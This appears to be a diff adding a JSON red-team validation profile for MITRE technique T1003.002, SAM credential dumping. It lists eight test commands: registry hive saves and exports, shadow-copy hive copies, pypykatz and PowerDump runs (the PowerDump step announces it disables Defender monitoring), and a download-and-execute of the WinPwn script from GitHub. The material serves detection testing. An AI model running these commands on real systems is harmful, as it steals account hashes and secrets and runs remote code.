@@ -1,0 +1,86 @@
+{
+  "profile_id": "profile_t1003_002",
+  "name": "T1003.002: OS Credential Dumping: Security Account Manager",
+  "tactical_phase": "Credential Access",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1003.002.",
+  "technique_ids": [
+    "T1003.002"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1003.002",
+      "technique_name": "OS Credential Dumping: Security Account Manager",
+      "name": "Registry dump of SAM, creds, and secrets",
+      "auto_generated_guid": "5c2571d0-1572-416d-9676-812e64ca9f44",
+      "executor": "command_prompt",
+      "command": "reg save HKLM\\sam %temp%\\sam\nreg save HKLM\\system %temp%\\system\nreg save HKLM\\security %temp%\\security\n"
+    },
+    {
+      "technique_id": "T1003.002",
+      "technique_name": "OS Credential Dumping: Security Account Manager",
+      "name": "Registry parse with pypykatz",
+      "auto_generated_guid": "a96872b2-cbf3-46cf-8eb4-27e8c0e85263",
+      "executor": "command_prompt",
+      "command": "\"#{venv_path}\\Scripts\\pypykatz\" live lsa \n"
+    },
+    {
+      "technique_id": "T1003.002",
+      "technique_name": "OS Credential Dumping: Security Account Manager",
+      "name": "esentutl.exe SAM copy",
+      "auto_generated_guid": "a90c2f4d-6726-444e-99d2-a00cd7c20480",
+      "executor": "command_prompt",
+      "command": "esentutl.exe /y /vss #{file_path} /d #{copy_dest}/#{file_name}\n"
+    },
+    {
+      "technique_id": "T1003.002",
+      "technique_name": "OS Credential Dumping: Security Account Manager",
+      "name": "PowerDump Hashes and Usernames from Registry",
+      "auto_generated_guid": "804f28fc-68fc-40da-b5a2-e9d0bce5c193",
+      "executor": "powershell",
+      "command": "Write-Host \"STARTING TO SET BYPASS and DISABLE DEFENDER REALTIME MON\" -fore green\nImport-Module \"PathToAtomicsFolder\\..\\ExternalPayloads\\PowerDump.ps1\"\nInvoke-PowerDump"
+    },
+    {
+      "technique_id": "T1003.002",
+      "technique_name": "OS Credential Dumping: Security Account Manager",
+      "name": "dump volume shadow copy hives with certutil",
+      "auto_generated_guid": "eeb9751a-d598-42d3-b11c-c122d9c3f6c7",
+      "executor": "command_prompt",
+      "command": "for /L %a in (1,1,#{limit}) do @(certutil -f -v -encodehex \"\\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy%a\\Windows\\System32\\config\\#{target_hive}\" %temp%\\#{target_hive}vss%a 2 >nul 2>&1) & dir /B %temp%\\#{target_hive}vss*\n"
+    },
+    {
+      "technique_id": "T1003.002",
+      "technique_name": "OS Credential Dumping: Security Account Manager",
+      "name": "dump volume shadow copy hives with System.IO.File",
+      "auto_generated_guid": "9d77fed7-05f8-476e-a81b-8ff0472c64d0",
+      "executor": "powershell",
+      "command": "1..#{limit} | % { \n try { [System.IO.File]::Copy(\"\\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy$_\\Windows\\System32\\config\\#{target_hive}\" , \"$env:TEMP\\#{target_hive}vss$_\", \"true\") } catch {}\n ls \"$env:TEMP\\#{target_hive}vss$_\" -ErrorAction Ignore\n}\n"
+    },
+    {
+      "technique_id": "T1003.002",
+      "technique_name": "OS Credential Dumping: Security Account Manager",
+      "name": "WinPwn - Loot local Credentials - Dump SAM-File for NTLM Hashes",
+      "auto_generated_guid": "0c0f5f06-166a-4f4d-bb4a-719df9a01dbb",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nsamfile -consoleoutput -noninteractive  "
+    },
+    {
+      "technique_id": "T1003.002",
+      "technique_name": "OS Credential Dumping: Security Account Manager",
+      "name": "Dumping of SAM, creds, and secrets(Reg Export)",
+      "auto_generated_guid": "21df41be-cdd8-4695-a650-c3981113aa3c",
+      "executor": "command_prompt",
+      "command": "reg export HKLM\\sam %temp%\\sam\nreg export HKLM\\system %temp%\\system\nreg export HKLM\\security %temp%\\security\n"
+    }
+  ]
+}
